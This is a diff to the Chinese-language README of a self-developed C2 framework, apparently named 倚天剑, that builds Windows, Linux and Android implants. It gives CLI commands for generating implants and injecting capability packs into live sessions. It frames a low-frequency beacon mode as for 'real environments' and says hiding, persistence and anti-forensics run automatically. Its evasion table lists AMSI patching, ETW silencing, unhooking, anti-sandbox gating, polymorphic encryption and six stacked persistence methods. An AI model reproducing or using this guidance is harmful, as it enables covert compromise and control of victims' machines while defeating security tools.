@@ -3,10 +3,12 @@
 **版本 1.0.0** · 变更记录见 [CHANGELOG.md](CHANGELOG.md) · 许可证 [MIT](LICENSE)
 
 自研 C2（Command & Control）框架。一套 team server + 多传输植入体 + Web 控制台，
-服务端纯标准库（不装任何第三方包也能跑），植入体可编成 C# 原生 exe（约 45~80 KB）、
-Linux 单文件 .py 或 Android APK（约 37 KB）。
+服务端纯标准库（不装任何第三方包也能跑），植入体可编成 C# 原生 exe（加壳约 153 KB）、
+Linux 单文件 .py（约 73 KB）或 Android APK（约 36 KB）。
 
 对接自研图形化分控的 REST 接口见 **[docs/api-v2.md](docs/api-v2.md)**。
+
+项目介绍演示文稿见 **[docs/倚天剑-产品介绍.pptx](docs/倚天剑-产品介绍.pptx)**（20 页，覆盖定位、协议栈、载荷体系与验证矩阵）。
 
 ---
 
@@ -85,7 +87,7 @@ python -c "import json,os;print(json.load(open(os.path.expanduser('~/.yitian/ser
 |---|---|---|
 | 快速上线 | 长连接（session），命令秒回 | 日常测试、自己盯着操作 |
 | 免杀优先 | 90 秒轮询（beacon，±40% 抖动），外连频率低 | 真实环境，愿意用延迟换隐蔽 |
-| 安卓 | APK，约 37 KB | Android 5.0+ |
+| 安卓 | APK，约 36 KB | Android 5.0+ |
 
 > 两个 C# 预设的加壳、自动隐藏、自动持久化、全部对抗与反取证链都是默认开启，
 > 运行即自动执行。选「免杀优先」不会让免杀能力变强，只是把外连频率从常驻换成
@@ -235,9 +237,9 @@ ssh -o ProxyCommand="nc -X 5 -x 127.0.0.1:1080 %h %p" user@10.0.0.50
 
 | 选项 | 体积 | 目标机要求 | 什么时候选 |
 |---|---|---|---|
-| C# 原生 exe | 45~80 KB | .NET Framework 2.0+（Win7 起自带） | Windows 目标，默认选它 |
-| Linux 单文件 .py | 约 40 KB | python3（目标机需自带解释器） | Linux 目标 |
-| Android APK | 37 KB | Android 5.0+ | 手机 |
+| C# 原生 exe | 约 153 KB（裸 353 KB） | .NET Framework 4.0+ | Windows 目标，默认选它 |
+| Linux 单文件 .py | 约 73 KB | python3（目标机需自带解释器） | Linux 目标 |
+| Android APK | 约 36 KB | Android 5.0+ | 手机 |
 
 端口由面板从服务端 `/api/env` 取实际监听值填好，不要手改。
 若与服务端真实监听不一致，点「生成」会弹窗拦截：端口错的载荷能构建、能运行，
@@ -447,8 +449,8 @@ shell cmd="wmic product get name,version" timeout=120
 | `reg` | `regread` `regwrite` `regdel` | 注册表读写删 |
 | `collect` | `collect` | 情报收集（主机/软件/自启动/服务/USB 历史/凭据线索） |
 
-分包的原因：体积就是特征。基础版 45 KB，全功能 80 KB，
-45 KB 的样本过静态扫描的概率明显更高。需要什么再注入什么，用完卸掉。
+分包的原因：体积就是特征。核心能力全部内置在 153 KB 的壳里，
+更大的能力按包下发、用完卸掉，不必让常驻样本一直背着全部代码。
 
 ## 3.2 服务端 CLI（PowerShell）
 
@@ -624,13 +626,13 @@ python -m yitian.server.cli gen --host 10.0.0.5 --port 9101 --name yj_child
 
 ## 4.3 能力包按需注入
 
-80 KB 的样本过静态扫描吃力，但不想砍功能。
+常驻样本体积越小越安全，但核心命令又不能砍。
 
-做法：构建时 `--lite`，只带 45 KB 核心，上线后按需注入。
+做法：基础命令编进壳里，扩展能力做成包，上线后按需注入。
 
 ```powershell
-# 构建瘦身版
-python -m yitian.server.cli gen --host 1.2.3.4 --lang cs --lite --name yj_slim
+# 构建基础版（153 KB，94 条内置命令够用）
+python -m yitian.server.cli gen --host 1.2.3.4 --lang cs --name yj_slim
 
 # 上线后按需注入
 python -m yitian.server.cli extend <会话ID> net -w      # 现在能 portscan 了
@@ -1174,7 +1176,6 @@ tools/                      运维与调试脚本
 | `_stat.py` | 统计代码行数、文件数 |
 | `_lint.py` / `_smoke.py` | 静态检查 / 冒烟测试 |
 | `_ui_check.py` / `_ui_shot.py` | 控制台页面元素检查 / 截图 |
-| `_make_pitch.py` | 生成介绍 PPT |
 
 > `_` 开头的是排查/验证用的一次性脚本，保留是为了下次遇到同类故障能直接复用。
 > 定位上线后静默掉线时优先看服务端日志与控制台事件流。
@@ -1213,7 +1214,7 @@ tools/                      运维与调试脚本
 | 层面 | 手段 | 效果 |
 |---|---|---|
 | 静态 | AST 压缩 + lzma + ChaCha20 + 多态 stub | 无源码、无字符串特征、每次哈希不同 |
-| 体积 | `--lite` 45 KB | 小体积样本过静态扫描概率更高 |
+| 体积 | 加壳后 153 KB（裸 353 KB，压到 43%） | 壳把源码与字符串特征一起吃掉 |
 | 运行时 | 去 hook / AMSI 补丁 / ETW 静音 / PEB 伪装 | 绕过用户态检测 |
 | 行为 | 反沙箱门禁 + 长休眠 | 熬过自动分析 |
 | 持久化 | 6 种手法叠加 | 单点被清还有备份 |
